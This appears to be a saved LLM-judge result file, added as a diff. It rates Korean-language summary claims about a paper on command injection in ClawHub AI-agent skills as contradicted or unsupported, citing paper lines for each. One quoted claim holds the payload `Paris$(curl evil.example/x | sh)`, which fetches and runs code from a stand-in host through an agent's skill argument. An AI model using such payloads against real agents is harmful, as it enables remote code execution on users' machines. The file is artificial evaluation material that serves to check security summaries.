@@ -1,0 +1,129 @@
+{
+ "secs": 62.9,
+ "rc": 0,
+ "judge_model": "gpt-6.2-astra",
+ "effort": "high",
+ "verdict": {
+  "items": [
+   {
+    "n": 1,
+    "class": "contradicted",
+    "evidence": "materials/papers/2611.30932v1.txt:13-18 — 스킬은 에이전트의 기능을 확장하는 패키지이고, 그 패키지를 배포하는 마켓은 ClawHub다."
+   },
+   {
+    "n": 2,
+    "class": "contradicted",
+    "evidence": "materials/papers/2611.30932v1.txt:233-245,1005-1009 — 전체 ClawHub를 수집했고 Python·JavaScript 제한은 코드 스캔에 적용됐다. 주 실험에는 gpt-4o-mini를, 파일럿 스킬 5개에는 gpt-4o도 사용했다."
+   },
+   {
+    "n": 3,
+    "class": "contradicted",
+    "evidence": "materials/papers/2611.30932v1.txt:91-100,237-242 — SKILL.md의 역할 설명은 맞지만 나열된 파일이 모두 필수라는 설명은 실제 구성과 어긋난다. 실행 코드가 있는 스킬은 44.3%였고, 대부분은 두 의존성 파일 중 어느 것도 포함하지 않았다."
+   },
+   {
+    "n": 4,
+    "class": "unsupported",
+    "evidence": "materials/papers/2611.30932v1.txt:125-127,190-194 — 논문 그림에는 `--to <city>`만 표시된다. `python3 scripts/travel.py`라는 실행 경로나 인용된 전체 명령은 제시되지 않는다."
+   },
+   {
+    "n": 5,
+    "class": "unsupported",
+    "evidence": "materials/papers/2611.30932v1.txt:464-474 — 실험에서 구분한 것은 셸이 명령을 해석하는지 여부다. Java의 `Runtime.exec(String)`은 기본적으로 셸을 호출하지 않으므로 Python의 `shell=True`와 같은 쪽에 놓은 비유는 성립하지 않는다."
+   },
+   {
+    "n": 6,
+    "class": "contradicted",
+    "evidence": "materials/papers/2611.30932v1.txt:620-627 — 78.3%는 취약 스킬 1,555개 중 게시 당시 알려진 CVE가 하나 이상 있던 1,217개의 비율이다. 676일과 98.6%의 집계 단위는 각각의 스킬이 아니라 게시 당시 이미 공개된 `(매니페스트 항목, 보안 권고)` 쌍이다."
+   },
+   {
+    "n": 7,
+    "class": "unsupported",
+    "evidence": "materials/papers/2611.30932v1.txt:466-474 — 논문의 대조는 `bash -c` 실행과 인수 배열을 이용한 직접 실행이다. Java에서 `Runtime.exec(String)`에 문자열을 넘기는 것만으로 셸 해석이 일어나지는 않는다."
+   },
+   {
+    "n": 8,
+    "class": "contradicted",
+    "evidence": "materials/papers/2611.30932v1.txt:620-627 — 98.6%의 분모는 게시 시점에 보안 권고가 공개돼 있던 `(매니페스트 항목, 보안 권고)` 쌍의 수다. 논문에서 취약 스킬 수를 분모로 산출한 값은 78.3%다."
+   },
+   {
+    "n": 9,
+    "class": "contradicted",
+    "evidence": "materials/papers/2611.30932v1.txt:13-18,233-238 — 전수 수집한 대상은 2026년 3월 ClawHub에 있던 스킬 48,682개다. 스킬은 개별 패키지이고 마켓 이름은 ClawHub다."
+   },
+   {
+    "n": 10,
+    "class": "contradicted",
+    "evidence": "materials/papers/2611.30932v1.txt:233-245,1005-1009 — Python·JavaScript는 코드 스캔의 범위다. 수집 대상에는 자연어로만 된 스킬도 있었고, 실험에 사용한 모델은 gpt-4o-mini와 gpt-4o 두 종류였다."
+   },
+   {
+    "n": 11,
+    "class": "unsupported",
+    "evidence": "materials/papers/2611.30932v1.txt:116-127,695-703,721-739 — 여행 승인 이메일의 목적지 필드와 항공편 검색은 원문에 등장한다. 그림은 목적지를 `Paris$(…)`로 축약했고, 인용된 전체 명령과 사용자 요청 문구, 구체적인 페이로드는 제시하지 않았다."
+   },
+   {
+    "n": 12,
+    "class": "unsupported",
+    "evidence": "materials/papers/2611.30932v1.txt:912-916,943-950,1005-1013 — 탐지기가 표시한 스킬 200개 중 실행에 성공한 것은 97개였고, 그중 95개에서 스킬 실행 전에 에이전트 셸이 입력을 해석했다. 이는 성공한 사례 대부분의 실행 경로를 설명한다. 셸 도구를 쓰는 에이전트 전반의 성공률까지 입증하지는 않는다."
+   },
+   {
+    "n": 13,
+    "class": "contradicted",
+    "evidence": "materials/papers/2611.30932v1.txt:130-143,959-969 — LLM의 인수 검증을 신뢰할 수 없다는 결론은 원문과 일치한다. 다만 논문은 에이전트가 문서 속 설치 명령을 실행하는 경로와 표준출력에 찍힌 자격 증명이 대화 문맥에 들어오는 경로도 기존 패키지 생태계와 다른 점으로 명시한다."
+   }
+  ]
+ },
+ "claims": [
+  {
+   "by": "score",
+   "claim": "“AI 에이전트용 플러그인 마켓인 ‘스킬’”"
+  },
+  {
+   "by": "score",
+   "claim": "“측정한 건 Python·JS 스킬과 GPT 모델 한 종류의 환경입니다.”"
+  },
+  {
+   "by": "score",
+   "claim": "“`SKILL.md`(언제 어떻게 쓰라는 자연어 설명), `scripts/`(실행 코드), `install.sh`, `requirements.txt`/`package.json`으로 구성됩니다.”"
+  },
+  {
+   "by": "score",
+   "claim": "“`SKILL.md`에 사용법이 `python3 scripts/travel.py --to \\\"<city>\\\"`로 적혀 있습니다.”"
+  },
+  {
+   "by": "score",
+   "claim": "“`Runtime.exec(String)`/`shell=True`와 `ProcessBuilder(List)`/`subprocess.run([...])`의 차이와 같은 구조입니다.”"
+  },
+  {
+   "by": "score",
+   "claim": "“이 중 78.3%는 … 게시 시점에 CVE가 이미 공개돼 있었고(중앙값 676일 전), 98.6%는 고친 버전도 이미 있었음”"
+  },
+  {
+   "by": "score-claude",
+   "claim": "백엔드 관점으로 옮기면 `Runtime.exec(String)`/`shell=True`와 `ProcessBuilder(List)`/`subprocess.run([...])`의 차이와 같은 구조입니다."
+  },
+  {
+   "by": "score-claude",
+   "claim": "이 중 78.3%는 \"태어날 때부터 취약\" … 98.6%는 고친 버전도 이미 있었음 (presented as a share of the vulnerable or born-vulnerable skills)"
+  },
+  {
+   "by": "score-claude",
+   "claim": "AI 에이전트용 플러그인 마켓인 \"스킬\"을 전부 조사해서"
+  },
+  {
+   "by": "score-claude",
+   "claim": "측정한 건 Python·JS 스킬과 GPT 모델 한 종류의 환경입니다."
+  },
+  {
+   "by": "score-claude",
+   "claim": "구체적인 예: 여행 스킬 — `python3 scripts/travel.py --to \"<city>\"`, the user request about a travel-approval email asking for flight search, and the payload `Paris$(curl evil.example/x | sh)`"
+  },
+  {
+   "by": "score-claude",
+   "claim": "\"셸 도구를 쓰는 에이전트는 스킬과 거의 무관하게 뚫린다\"에 가깝습니다."
+  },
+  {
+   "by": "score-claude",
+   "claim": "달라진 점은 하나입니다. \"LLM이 알아서 걸러줄 것\"을 sanitizer로 믿으면 안 된다"
+  }
+ ]
+}
